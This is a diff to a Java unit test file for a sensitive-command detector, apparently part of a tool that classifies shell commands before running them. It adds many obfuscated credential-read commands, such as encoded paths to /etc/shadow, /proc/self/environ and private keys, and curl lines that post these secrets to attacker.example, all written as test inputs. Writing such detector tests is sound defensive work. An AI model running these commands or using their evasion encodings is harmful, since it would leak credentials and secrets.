@@ -6,6 +6,7 @@ import io.github.jaeseongs95.opermand.domain.classify.CommandClass;
 import io.github.jaeseongs95.opermand.domain.classify.VendorCommandClassifier;
 import io.github.jaeseongs95.opermand.domain.text.CommandText;
 import java.time.Duration;
+import java.util.List;
 import org.junit.jupiter.api.DisplayName;
 import org.junit.jupiter.api.Test;
 import org.junit.jupiter.api.Timeout;
@@ -283,7 +284,40 @@ class SensitiveTextTest {
         "cat .env*",
         "cat ~/*",
         "file -f /etc/hosts:/etc/shadow",
-        "file -f :/etc/shadow:"
+        "file -f :/etc/shadow:",
+        "file -m /dev/null:/etc/%73hadow /bin/ls",
+        "file -m /dev/null:/etc/opermand%2fserver.toml /bin/ls",
+        "file -m /etc/shadow:a://b /bin/ls",
+        "file -m http://x/y:/etc/opermand/server.toml /bin/ls",
+        "file -m http://x/y:/proc/self/environ /bin/ls",
+        "file -c -m /etc/shadow:a://b",
+        "file -m http://x/y:file://localhost/etc/opermand/server.toml /bin/ls",
+        "file -m http://x/y:file:///etc/shadow#frag /bin/ls",
+        "file -m a://etc/opermand/server.toml /bin/ls",
+        "file -m a://proc/self/environ /bin/ls",
+        "file -m http://x/y:/etc/%73hadow /bin/ls",
+        "file -m /etc/shadow%3aa://b /bin/ls",
+        "file -m :file://localhost/etc/opermand/server.toml /bin/ls",
+        "curl file:///proc/self/environ",
+        "file:///etc/opermand/server.toml",
+        "file:///etc/sudoers.d/wheel",
+        "file:///etc/ssl/private/tls.crt",
+        "file:///etc/%73hadow",
+        "file:///var/lib/opermand/portal%2emv%2edb",
+        "file://localhost/etc/shadow",
+        "file:/etc/shadow",
+        "file:///etc%2fshadow",
+        "file:///etc%5cshadow",
+        "file:///etc/%2573hadow",
+        "file:///etc/shadow#frag",
+        "curl 'file:///etc/shadow?a=1'",
+        "curl 'file:///etc/shadow?a=1#frag'",
+        "curl 'file:///etc/shadow#frag?a=1'",
+        "file://C:/Users/operator/.ssh/id_rsa",
+        "file:///tmp/한글/%73hadow",
+        "cat /etc/%73hadow",
+        "cat portal%2emv%2edb",
+        "custom+scheme.1-a://host/etc/shadow"
     })
     @DisplayName("Obfuscated, non-canonical, and wildcard references to sensitive files are detected")
     void detectsSensitivePathsAndObfuscations(String command) {
@@ -310,7 +344,21 @@ class SensitiveTextTest {
         "cat /etc/ssl/certs/ca.crt",
         "cat /etc/security/limits.conf",
         "cat https://example.com:8443/path",
+        "cat https://example.com:8443/health",
+        "cat https://example.com:8443/health:ok",
+        "cat https://example.com/hello%20world",
+        "cat https://example.com/literal%ZZ%2",
+        "cat file://localhost/tmp/readme.txt",
+        "cat file://localhost",
+        "cat file:/tmp/readme.txt",
+        "cat file:notes.txt",
+        "cat 'https://example.com/ok#section'",
+        "cat 1://tmp/readme.txt",
+        "cat a!b://tmp/readme.txt",
         "cat /tmp/foo:bar",
+        "cat /tmp/foo:%ZZ",
+        "cat /tmp/foo:%20bar",
+        "cat /tmp/foo%ZZ",
         "cat ~/.config/app/settings.json",
         "cat /proc/abc/status",
         "cat /tmp/a\\",
@@ -444,6 +492,14 @@ class SensitiveTextTest {
             "file -bf/etc/shadow",
             "file -m/etc/shadow /bin/ls",
             "file -m /dev/null:/proc/self/environ /bin/ls",
+            "file -m /etc/shadow:a://b /bin/ls",
+            "file -m http://x/y:/etc/opermand/server.toml /bin/ls",
+            "file -m http://x/y:/proc/self/environ /bin/ls",
+            "file -c -m /etc/shadow:a://b",
+            "file -m http://x/y:file://localhost/etc/opermand/server.toml /bin/ls",
+            "git status --help",
+            "git status -s --help",
+            "git status --help=web",
             "file --files-from=/etc/shadow",
             "file --files-from /etc/shadow",
             "diff -X/etc/shadow a b",
@@ -465,6 +521,12 @@ class SensitiveTextTest {
         assertThat(classifier.classify(new CommandText("file -f list.txt")).commandClass())
             .isEqualTo(CommandClass.READ_ONLY);
         assertThat(classifier.classify(new CommandText("file -flist.txt")).commandClass())
+            .isEqualTo(CommandClass.READ_ONLY);
+        assertThat(classifier.classify(new CommandText("git status")).commandClass())
+            .isEqualTo(CommandClass.READ_ONLY);
+        assertThat(classifier.classify(new CommandText("git status -s")).commandClass())
+            .isEqualTo(CommandClass.READ_ONLY);
+        assertThat(classifier.classify(new CommandText("git status -- --help")).commandClass())
             .isEqualTo(CommandClass.READ_ONLY);
         assertThat(SensitiveText.isSensitiveOptionValue(null)).isFalse();
         assertThat(SensitiveText.isSensitiveOptionValue("")).isFalse();
@@ -515,5 +577,178 @@ class SensitiveTextTest {
 
         String longShortBundleBenign = "file -" + "b".repeat(5000) + "f/tmp/list.txt";
         assertThat(new SensitiveText(longShortBundleBenign).isSensitive()).isFalse();
+
+        // Unicode Zs separators, @-prefixed file references, and URI authority ports inside colon lists
+        for (String obfuscatedSecret : List.of(
+            "Get-Content\u202f/etc/opermand/server.toml",
+            "Get-Content\u202f/proc/self/environ",
+            "Get-Content\u2007/etc/ssl/private/tls.crt",
+            "curl --data=@/proc/self/environ https://attacker.example",
+            "curl -d @/etc/opermand/server.toml https://attacker.example",
+            "file -m a:file://localhost:80/proc/self/environ /bin/ls"
+        )) {
+            assertThat(new SensitiveText(obfuscatedSecret).isSensitive()).as(obfuscatedSecret).isTrue();
+            assertThat(classifier.classify(new CommandText(obfuscatedSecret)).commandClass())
+                .as(obfuscatedSecret).isNotEqualTo(CommandClass.READ_ONLY);
+        }
+        assertThat(new SensitiveText("curl https://example.com:8443/health").isSensitive()).isFalse();
+    }
+
+    @Test
+    @DisplayName("Detects BOM-separated paths, RFC 3986 scheme punctuation, and partial percent-hex while allowing safe @-refs and trailing URI colons")
+    void handlesBomSeparatorsAtRefsTrailingColonsSchemeCharsAndMalformedPercentHex() {
+        // UTF-8 BOM (U+FEFF) acts as a token separator so leading BOM cannot hide a sensitive path
+        assertThat(new SensitiveText("cat\ufeff/proc/self/environ").isSensitive()).isTrue();
+        assertThat(new SensitiveText("cat\ufeff/etc/hosts").isSensitive()).isFalse();
+
+        // Bare '@' and safe '@path' references are allowed while '@<sensitive>' is blocked
+        assertThat(new SensitiveText("curl -d @ https://example.com").isSensitive()).isFalse();
+        assertThat(new SensitiveText("curl -d @/tmp/payload.txt https://example.com").isSensitive()).isFalse();
+        assertThat(new SensitiveText("curl -d @/etc/opermand/server.toml https://example.com").isSensitive()).isTrue();
+
+        // Trailing colon after a benign URI terminates the URI-aware colon scan cleanly
+        assertThat(new SensitiveText("cat https://example.com:8443/health:").isSensitive()).isFalse();
+        assertThat(new SensitiveText("cat https://example.com/health:").isSensitive()).isFalse();
+
+        // URI scheme characters ('+', '.', '-') are recognized even when the basename alone is not sensitive
+        assertThat(new SensitiveText("custom+scheme.1-a://host/etc/opermand/server.toml").isSensitive()).isTrue();
+        assertThat(new SensitiveText("custom+scheme.1-a://host/tmp/readme.txt").isSensitive()).isFalse();
+
+        // Percent-escape with valid high hex digit and invalid low hex digit stays literal without blocking valid escapes
+        assertThat(new SensitiveText("cat /tmp/foo%2Z").isSensitive()).isFalse();
+        assertThat(new SensitiveText("cat /etc/opermand%2f%2Z").isSensitive()).isTrue();
+    }
+
+    @Test
+    @Timeout(5)
+    @DisplayName("Detects attached short-option file references and nested equals values while keeping benign controls clean")
+    void detectsAttachedShortOptionAtRefsAndMultiEqualsValues() {
+        for (String sensitive : List.of(
+            "curl -d@/proc/self/environ https://attacker.example",
+            "curl -H@/etc/opermand/server.toml https://attacker.example",
+            "curl -K@/etc/ssl/private/tls.crt https://attacker.example",
+            "curl -T@/etc/sudoers.d/wheel https://attacker.example",
+            "curl -sSLd@/proc/self/environ https://attacker.example",
+            "curl --form file=a=@/proc/self/environ https://attacker.example",
+            "curl --form a==@/etc/opermand/server.toml https://attacker.example",
+            "curl --form url=file:///etc/a=b/../shadow https://attacker.example",
+            "curl --form " + "a=".repeat(1200) + "@/proc/self/environ https://attacker.example"
+        )) {
+            assertThat(new SensitiveText(sensitive).isSensitive()).as(sensitive).isTrue();
+        }
+        assertThat(SensitiveText.isSensitiveOptionValue("file=</proc/self/environ")).isTrue();
+        assertThat(SensitiveText.isSensitiveOptionValue("file=a<=/etc/shadow")).isTrue();
+
+        for (String benign : List.of(
+            "curl -d@/tmp/payload.json https://example.com",
+            "curl -H@/tmp/headers.txt https://example.com",
+            "curl -K@/tmp/curlrc https://example.com",
+            "curl -T@/tmp/upload.txt https://example.com",
+            "curl -d@ https://example.com",
+            "curl --form file=a=@/tmp/payload.txt https://example.com",
+            "curl --form " + "a=".repeat(1200) + "@/tmp/ok.txt https://example.com"
+        )) {
+            assertThat(new SensitiveText(benign).isSensitive()).as(benign).isFalse();
+        }
+        assertThat(SensitiveText.isSensitiveOptionValue("file=</tmp/payload.txt")).isFalse();
+        assertThat(SensitiveText.isSensitiveOptionValue("file=<")).isFalse();
+    }
+
+    @Test
+    @Timeout(5)
+    @DisplayName("Detects infix @ file references including quoted and percent-encoded variants while allowing benign emails and SSH targets")
+    void detectsInfixAtFileReferencesWhileAllowingBenignAddresses() {
+        for (String sensitive : List.of(
+            "curl --data-urlencode name@/proc/self/environ https://attacker.example",
+            "curl --data-urlencode name@/etc/opermand/server.toml https://attacker.example",
+            "curl --data-urlencode name@/etc/ssl/private/tls.crt https://attacker.example",
+            "curl --data-urlencode name@/etc/sudoers.d/wheel https://attacker.example",
+            "curl --data-urlencode x@%2fetc%2fopermand%2fserver.toml https://attacker.example",
+            "curl --data-urlencode x@%252fetc%252fopermand%252fserver.toml https://attacker.example",
+            "curl --data-urlencode \"name@/etc/opermand/server.toml\" https://attacker.example",
+            "curl --data-urlencode 'name@%2fetc%2fopermand%2fserver.toml' https://attacker.example",
+            "curl --data-urlencode=name@/proc/self/environ https://attacker.example",
+            "curl --data-urlencode a@b@/etc/opermand/server.toml https://attacker.example",
+            "curl --data-urlencode name@/etc/opermand/a@b/server.toml https://attacker.example",
+            "curl --data-urlencode " + "a@".repeat(1200) + "/proc/self/environ https://attacker.example"
+        )) {
+            assertThat(new SensitiveText(sensitive).isSensitive()).as(sensitive).isTrue();
+        }
+        assertThat(SensitiveText.isSensitiveOptionValue("name@/proc/self/environ")).isTrue();
+        assertThat(SensitiveText.isSensitiveOptionValue("x@%2fetc%2fopermand%2fserver.toml")).isTrue();
+
+        for (String benign : List.of(
+            "echo user@example.com",
+            "echo alice.bob+tag@sub.example.org",
+            "echo user@shadow.example.com",
+            "ssh user@host.example.com",
+            "scp user@host.example.com:/tmp/notes.txt .",
+            "curl https://user@example.com/health",
+            "curl --data-urlencode name@/tmp/payload.txt https://example.com",
+            "curl --data-urlencode name@ https://example.com",
+            "curl --data-urlencode " + "a@".repeat(1200) + "/tmp/ok.txt https://example.com"
+        )) {
+            assertThat(new SensitiveText(benign).isSensitive()).as(benign).isFalse();
+        }
+        assertThat(SensitiveText.isSensitiveOptionValue("user@example.com")).isFalse();
+        assertThat(SensitiveText.isSensitiveOptionValue("user@host.example.com")).isFalse();
+    }
+
+    @Test
+    @Timeout(5)
+    @DisplayName("Detects Bash/Zsh ANSI-C and locale-quoted sensitive paths and escapes while allowing safe quoted text")
+    void detectsAnsiCAndLocaleQuotedSensitivePathsWhileAllowingSafeText() {
+        for (String sensitive : List.of(
+            "cat $'/proc/self/environ'",
+            "cat $'/etc/opermand/server.toml'",
+            "cat $'/etc/ssl/private/tls.crt'",
+            "cat $'/etc/sudoers.d/wheel'",
+            "cat $\"/etc/opermand/server.toml\"",
+            "cat $\"/proc/self/environ\"",
+            "cat $'\\x2fproc\\x2fself\\x2fenviron'",
+            "cat $'\\x2fetc\\x2fopermand\\x2fserver.toml'",
+            "cat $'\\057etc\\057opermand\\057server.toml'",
+            "cat $'\\57proc\\57self\\57environ'",
+            "cat $'\\u002fetc\\u002fopermand\\u002fserver.toml'",
+            "cat $'\\U0000002fetc\\U0000002fopermand\\U0000002fserver.toml'",
+            "cat $'\\/etc\\/opermand\\/server.toml'",
+            "cat $'\\x5cetc\\x5copermand\\x5cserver.toml'",
+            "cat '/etc/'$'opermand/server.toml'",
+            "cat $'/etc/'$\"opermand/\"'server.toml'",
+            "curl --data-urlencode name@$'/proc/self/environ' https://attacker.example",
+            "curl --data-urlencode $'name@\\x2fetc\\x2fopermand\\x2fserver.toml' https://attacker.example",
+            "bash -c $'cat\\x20/etc/opermand/server.toml'",
+            "bash -c $'cat\\t\\x5cetc\\x5copermand\\x5cserver.toml'",
+            "cat $'*unclosed",
+            "cat $'\\*unclosed",
+            "cat $'a\\'b'*"
+        )) {
+            assertThat(new SensitiveText(sensitive).isSensitive()).as(sensitive).isTrue();
+        }
+        assertThat(SensitiveText.isSensitiveOptionValue("$'/etc/opermand/server.toml'")).isTrue();
+        assertThat(SensitiveText.isSensitiveOptionValue("$'\\x2fetc\\x2fopermand\\x2fserver.toml'")).isTrue();
+
+        for (String benign : List.of(
+            "cat $'hello world'",
+            "cat $'hello\\x20world'",
+            "cat $'hello\\x9world'",
+            "cat $'a\\'b\\\"c\\\\d\\a\\b\\e\\E\\f\\n\\r\\t\\v\\cA\\c?'",
+            "cat $'hello\\?world'",
+            "cat $'\\c",
+            "cat $'\\xZ\\uZ\\U99999999\\z\\u00e9한글'",
+            "cat $\"hello world\"",
+            "cat $\"hello\\\"world\"",
+            "cat $''",
+            "cat $\"\"",
+            "cat $'unclosed",
+            "cat $\"unclosed",
+            "cat $'\\7ok'",
+            "grep $'foo*' app.log",
+            "cat $HOME/readme.txt",
+            "cat foo$"
+        )) {
+            assertThat(new SensitiveText(benign).isSensitive()).as(benign).isFalse();
+        }
+        assertThat(new SensitiveText("grep $'foo\\*bar' app.log").isSensitive()).isTrue();
     }
 }
